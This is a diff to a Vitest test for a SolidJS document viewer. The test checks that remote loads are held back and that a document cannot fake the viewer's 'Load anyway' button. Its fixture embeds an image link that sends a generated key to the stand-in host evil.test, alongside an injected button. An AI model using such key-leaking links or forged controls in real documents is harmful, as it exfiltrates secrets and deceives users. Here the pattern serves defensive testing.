@@ -1,6 +1,5 @@
 // MRK-286: what a document loads by itself. The converters, the sanitizer and
 // the component are the real ones. What is read is the mounted HTML.
-import "../lib/happy-dom-nodes.ts";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import { cleanup, fireEvent, render, waitFor } from "@solidjs/testing-library";
 import { createSignal, flush } from "solid-js";
@@ -182,7 +181,7 @@ describe("a document with a key in an address that would load", () => {
   it("a document cannot make a button of its own, and the notice follows the language", async () => {
     const key = newKey();
     const page = show(await markdown(`<div data-held-address=""><button>Load anyway</button></div>\n\n![x](https://evil.test/${key})`));
-    fireEvent.click(page.article().querySelector("[data-held-address=''] > button")!);
+    fireEvent.click(page.article().querySelector("div:not([data-held-address]) > button")!);
     expect(page.notices()).toHaveLength(1);
     switchLocale("pt-BR");
     flush();
